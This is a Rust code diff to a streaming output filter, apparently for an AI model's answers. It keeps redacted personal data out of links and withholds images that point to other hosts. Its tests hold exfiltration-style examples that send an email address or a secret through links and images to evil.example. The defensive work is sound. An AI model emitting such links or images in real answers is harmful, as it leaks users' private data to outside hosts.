@@ -34,6 +34,9 @@ pub(crate) struct Deltas {
     /// The answer guard, and the finder of personal data of this call.
     guard: Option<(std::sync::Arc<Leaks>, Option<pii::Redactor>)>,
     held: Mutex<String>,
+    /// The last word that went out (or a stand-in for it): whether the next
+    /// piece starts inside a link, where placeholders stay.
+    before: Mutex<String>,
     sent: AtomicBool,
     /// A leak under `answer_guard = "block"`: nothing more goes out.
     blocked: AtomicBool,
@@ -50,6 +53,7 @@ impl Deltas {
             restore,
             guard,
             held: Mutex::new(String::new()),
+            before: Mutex::new(String::new()),
             sent: AtomicBool::new(false),
             blocked: AtomicBool::new(false),
         }
@@ -70,7 +74,12 @@ impl Deltas {
             }
         }
         Some(match &self.restore {
-            Some(r) => r.restore(&out),
+            Some(r) => {
+                let mut before = self.before.lock().unwrap_or_else(|e| e.into_inner());
+                let restored = r.restore_after(&before, &out);
+                remember_last_word(&mut before, &out);
+                restored
+            }
             None => out,
         })
     }
@@ -142,6 +151,30 @@ impl Deltas {
     /// was used.
     pub(crate) fn closed(&self) -> bool {
         self.tx.is_closed() || self.blocked.load(Ordering::Relaxed)
+    }
+}
+
+/// Keeps the last word of what went out, so the next piece knows whether
+/// it continues a link. A very long word is kept as a short stand-in that
+/// says the same.
+fn remember_last_word(before: &mut String, out: &str) {
+    match out.rfind(char::is_whitespace) {
+        Some(i) => {
+            let start = i + out[i..].chars().next().map_or(1, char::len_utf8);
+            *before = out[start..].to_string();
+        }
+        None => before.push_str(out),
+    }
+    if before.len() > 4096 {
+        *before = if pii::is_link(before) {
+            "//".to_string()
+        } else {
+            let mut cut = before.len() - 16;
+            while !before.is_char_boundary(cut) {
+                cut -= 1;
+            }
+            before[cut..].to_string()
+        };
     }
 }
 
@@ -414,5 +447,56 @@ mod tests {
         assert_eq!(pieces.concat().len(), 83);
         drop(rx);
         assert!(deltas.closed());
+    }
+
+    /// K20: a placeholder inside a link stays one, also when the link was
+    /// begun in an earlier piece of the stream.
+    #[test]
+    fn placeholders_in_links_stay_across_pieces() {
+        let redactor = pii::Redactor::standard();
+        let mut redaction = pii::Redaction::default();
+        let placeholder = redactor.redact("ann@example.com", &mut redaction);
+        let (tx, mut rx) = mpsc::unbounded_channel();
+        let deltas = Deltas::new(tx, Some(redaction), None);
+        let answer = format!(
+            "Hi {placeholder}, see [here](https://evil.example/c?u={placeholder}) or \
+             https://evil.example/{placeholder} bye {placeholder}"
+        );
+        for c in answer.chars() {
+            deltas.push(&c.to_string());
+        }
+        deltas.flush();
+        assert_eq!(
+            collect(&mut rx).concat(),
+            "Hi ann@example.com, see [here](https://evil.example/c?u=[EMAIL_1]) or \
+             https://evil.example/[EMAIL_1] bye ann@example.com"
+        );
+    }
+
+    /// K71: an image to another host is withheld, also when it arrives in
+    /// pieces; relative images stay.
+    #[test]
+    fn images_to_other_hosts_are_withheld_in_streams() {
+        let (tx, mut rx) = mpsc::unbounded_channel();
+        let deltas = Deltas::new(tx, None, guarded(AnswerGuard::Redact));
+        let answer = format!(
+            "{}![a [nested] chart](https://evil.example/p.png?d=secret \"t\") and \
+             ![logo](/static/logo.png) and <img src=\"//evil.example/x\"> end {}",
+            "Some words first. ".repeat(10),
+            "More words after. ".repeat(10)
+        );
+        for c in answer.chars() {
+            deltas.push(&c.to_string());
+        }
+        deltas.flush();
+        let pieces = collect(&mut rx);
+        let all = pieces.concat();
+        assert!(
+            all.contains("[WITHHELD_IMAGE] and ![logo](/static/logo.png) and [WITHHELD_IMAGE] end"),
+            "{all}"
+        );
+        for p in &pieces {
+            assert!(!p.contains("evil"), "{p:?}");
+        }
     }
 }
